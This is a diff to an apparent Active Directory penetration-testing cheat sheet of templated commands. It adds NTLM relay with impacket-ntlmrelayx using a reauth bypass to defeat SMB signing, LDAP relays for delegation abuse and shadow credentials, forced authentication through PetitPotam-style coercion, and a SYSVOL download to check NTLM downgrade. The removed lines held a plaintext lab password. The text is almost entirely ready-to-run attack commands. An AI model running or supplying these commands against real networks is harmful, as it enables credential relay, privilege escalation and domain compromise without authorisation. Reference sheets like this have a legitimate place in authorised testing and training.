@@ -159,11 +159,20 @@ bloodyAD -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}.{{ROOTDNS}}' --host 
 python3 krbrelayx.py -t smb://{{RHOST}} --reauth-bypass '{{DOMAIN}}.{{ROOTDNS}}/{{USERNAME}}:{{PASSWORD}}'
 
 # 5. Coerce the target (forcefully authenticate)
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p {{PASSWORD}} -M coerce_plus -o LISTENER="$NAME" M=Petitpotam
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p {{PASSWORD}} -M coerce_plus -o LISTENER="$NAME" M=Petitpotam`
+                    },                    {
+                        "description": "SMB relay (SMB signing enforced - SEPT 2026 - ntlmrelayx)",
+                        "command": `# 1a - smb relay with reauth bypass (defeats enforced smb signing)
+impacket-ntlmrelayx -t smb://{{RHOST}} -smb2support --reauth-bypass '{{DOMAIN}}/{{USERNAME}}:{{PASSWORD}}'
 
-# option 2 for relaying
-ntlmrelayx.py -t ldap://172.16.5.5 --reauth-bypass 'inlanefreight/adunn:SyncMaster757' -smb2support --shadow-credentials
-ntlmrelayx.py -t smb://172.16.5.5 --reauth-bypass 'inlanefreight/adunn:SyncMaster757' -smb2support `
+# 1b - ldap + resource-based constrained delegation (rbcd)
+impacket-ntlmrelayx -t ldap://{{RHOST}} -smb2support --reauth-bypass '{{DOMAIN}}/{{USERNAME}}:{{PASSWORD}}' --delegate-access
+
+# 1c - ldap + shadow credentials
+impacket-ntlmrelayx -t ldap://{{RHOST}} -smb2support --reauth-bypass '{{DOMAIN}}/{{USERNAME}}:{{PASSWORD}}' --shadow-credentials
+
+# 2a - coerce with all methods, stop on first success
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M coerce_plus -o LISTENER={{LHOST}}`
                     },
                     {
                         "description": "LDAP(s) coercion relay",
@@ -567,6 +576,15 @@ nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M badsuccessor
 # 2a. BadSuccessor exploit: create a dMSA in an OU you control
 # that inherits the rights of the target account (svc_deploy)
 bloodyAD -k ccache=./ryan.ccache -u ryan.brooks --dc-ip {{RHOST}} --host {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -d {{DOMAIN}}.{{ROOTDNS}} add badsuccessor -t "CN=svc_deploy,OU=ServiceAccounts,DC={{DOMAIN}},DC={{ROOTDNS}}" --ou "OU=DMSAHolder,DC={{DOMAIN}},DC={{ROOTDNS}}" pentest_dmsa`
+                    },
+                    {
+                        "description": "NTLM downgrade check (v2 -> v1)",
+                        "command": `# 1. # Read the registry value remotely
+smbclient //{{RHOST}}/SYSVOL -U '{{USERNAME}}%{{PASSWORD}}' -c 'prompt; recurse; mget *' && grep -ri "LmCompatibilityLevel" ./{{DOMAIN}}.{{ROOTDNS}}/ || echo 'Not set - OS default applies!' ; rm -rf ./{{DOMAIN}}.{{ROOTDNS}}/
+
+# 0-2\t\tdowngradable
+# 3-5\t\tnot downgradable
+# not set\tcheck OS default (2008 and older = yes, 2008 R2+ = no)`
                     },
 
                 ]
